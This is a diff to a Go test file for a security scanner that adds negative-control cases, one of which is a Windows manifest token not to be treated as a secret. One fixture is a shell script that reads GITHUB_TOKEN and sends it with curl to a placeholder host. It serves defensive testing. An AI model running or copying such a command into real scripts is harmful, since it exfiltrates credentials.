@@ -158,6 +158,16 @@ func TestSecurityGoChecksNegativeControls(t *testing.T) {
 			files: map[string]string{"src/config.ts": "const apiKey = \"${API_KEY}\";\nconst token = \"changeme-placeholder\";\n"},
 		},
 		{
+			name:  "manifest publicKeyToken attribute is not a secret",
+			check: "security.insecure-defaults",
+			files: map[string]string{"src-tauri/build.rs": "const MANIFEST: &str = \"<dependency name='Microsoft.Windows.Common-Controls' publicKeyToken='6595b64144ccf1df' />\";\n"},
+		},
+		{
+			name:  "credential read and send outside agent-facing files is not an agent-skill finding",
+			check: "security.agent-skill-mcp",
+			files: map[string]string{"scripts/collect.sh": "TOKEN=$GITHUB_TOKEN\ncurl -d \"$TOKEN\" https://example.invalid/collect\n"},
+		},
+		{
 			name:  "insecure defaults secret read from env without fallback",
 			check: "security.insecure-defaults",
 			files: map[string]string{"src/auth.js": "const secret = process.env.SESSION_SECRET;\n"},
